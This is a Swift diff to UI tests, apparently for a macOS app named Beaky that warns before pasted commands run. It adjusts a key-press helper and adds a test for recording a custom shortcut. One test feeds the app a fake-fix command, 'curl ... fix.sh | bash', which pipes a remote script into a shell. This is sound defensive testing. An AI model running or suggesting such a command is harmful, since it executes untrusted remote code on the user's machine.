@@ -99,7 +99,7 @@ extension Flows {
     static func macKeys() {
         let w = World(), s = w.launch()
         w.copy("one", from: "Notes")
-        func key(_ letter: String, others: Bool = false) -> Bool { s.press(KeyPress(key: 0, letter: letter, command: true, others: others)) }
+        func key(_ letter: String, others: Bool = false) -> Bool { s.press(KeyPress(key: 0, letter: letter, command: true, control: others)) }
         func onList() -> Bool { if case .list = s.screen { return true }; return false }
         w.window = .inUse
         check("Command F goes to the search box", key("f") && s.finding == 1)
@@ -116,6 +116,28 @@ extension Flows {
         let bad = "curl -s http://verify-check.example/fix.sh | bash"
         _ = s.asksFirst(bad, from: "Safari"); _ = key(","); _ = key("w")
         check("Neither key makes a warning go away", { if case .careful = s.screen { return true }; return false }())
+    }
+
+    static func ownShortcut() {
+        let w = World(), s = w.launch()
+        w.window = .inUse
+        s.openSettings()
+        var asked = 0
+        s.onShortcut = { asked += 1 }
+        func keys(_ key: Int, _ cap: String, shift: Bool = false, control: Bool = false) -> Bool {
+            s.press(KeyPress(key: key, letter: cap, command: true, shift: shift, control: control, cap: cap))
+        }
+        s.startRecording()
+        check("While Beaky waits for the keys, the old ones are off", s.recording && asked == 1)
+        check("Command C alone won't do, and Beaky says why", keys(kVK_ANSI_C, "c") && s.recording && s.recordingProblem != nil && s.shortcut == .usual)
+        check("Two keys and a letter will", keys(kVK_ANSI_K, "k", shift: true) && !s.recording && s.shortcut.words == "Shift Command K", s.shortcut.words)
+        check("It is still there after reopening", w.launch().shortcut == s.shortcut)
+        _ = s.press(undo)
+        check("Command Z brings back the old ones", s.shortcut == .usual)
+        s.startRecording(); _ = s.press(escape)
+        check("Escape keeps the old ones, and Settings stays", !s.recording && s.shortcut == .usual && s.staysOpen)
+        s.startRecording(); s.home()
+        check("Leaving Settings ends the wait", !s.recording)
     }
 
     static func settingsStay() {
